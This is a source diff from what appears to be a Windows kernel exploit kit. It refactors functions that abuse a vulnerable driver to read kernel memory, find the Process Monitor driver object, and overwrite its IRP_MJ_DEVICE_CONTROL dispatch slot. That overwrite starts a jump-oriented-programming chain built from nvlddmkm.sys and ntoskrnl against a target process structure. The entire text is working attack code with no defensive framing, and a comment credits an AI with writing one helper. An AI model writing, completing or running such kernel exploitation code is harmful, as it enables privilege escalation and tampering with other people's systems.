@@ -1,7 +1,7 @@
-#include "jop.h"
+#include "kit.h"
 
 //idk how to write this function this was ai sorry
-UINT64 deviceObjectFromHandle(HANDLE hDevice, VulnerableDriver& driver) {
+UINT64 Kit::deviceObjectFromHandle(HANDLE hDevice) {
     auto NtQuerySysInfo = (pNtQuerySystemInformation)GetProcAddress(GetModuleHandleA("ntdll.dll"), "NtQuerySystemInformation");
     if (!NtQuerySysInfo) return 0;
 
@@ -29,8 +29,7 @@ UINT64 deviceObjectFromHandle(HANDLE hDevice, VulnerableDriver& driver) {
 
 // i wrote theese tho
 
-void startjop(VulnerableDriver& driver, const kerneloffsets& offsets, UINT64 targetEProcess,
-    UINT64 nvBase, UINT64 ntosBase, UINT64 deviceObject, UINT64 ioctlSlotAddr, HANDLE hDevice) {
+void Kit::startjop(UINT64 targetEProcess,UINT64 nvBase, UINT64 ntosBase, UINT64 deviceObject, UINT64 ioctlSlotAddr, HANDLE hDevice) {
 
     UINT64 fakeObject = deviceObject + 0x100; //move 100 forward so i can call this twice without curropting everything
 
@@ -61,8 +60,8 @@ void startjop(VulnerableDriver& driver, const kerneloffsets& offsets, UINT64 tar
 }
 
 
-void setupjop(VulnerableDriver& driver, const kerneloffsets& offsets, UINT64 targetEProcess) {
-    UINT64 nvBase = getkrnlbase(driver, offsets, "nvlddmkm.sys");
+void Kit::setupjop(UINT64 targetEProcess) {
+    UINT64 nvBase = getkrnlbase("nvlddmkm.sys");
     UINT64 ntosBase = offsets.NTOSKRNLbase;
 
     HANDLE hDevice = CreateFileA("\\\\.\\GLOBALROOT\\Device\\ProcmonDebugLogger",
@@ -77,7 +76,7 @@ void setupjop(VulnerableDriver& driver, const kerneloffsets& offsets, UINT64 tar
         return;
     }
 
-    UINT64 deviceObject = deviceObjectFromHandle(hDevice, driver);
+    UINT64 deviceObject = deviceObjectFromHandle(hDevice);
     UINT64 driverObject = 0;
     if (deviceObject) driver.Read(&driverObject, deviceObject + 0x8, 8);
 
@@ -89,7 +88,7 @@ void setupjop(VulnerableDriver& driver, const kerneloffsets& offsets, UINT64 tar
         UINT64 ioctlSlotAddr = driverObject + 0x70 + (0x0E * 8); // IRP_MJ_DEVICE_CONTROL
         printf("ioctlslotaddress we are overwriding: %llx\n", ioctlSlotAddr);
 
-        startjop(driver, offsets, targetEProcess, nvBase, ntosBase, deviceObject, ioctlSlotAddr, hDevice);
+        startjop(targetEProcess, nvBase, ntosBase, deviceObject, ioctlSlotAddr, hDevice);
     }
     return;
 }
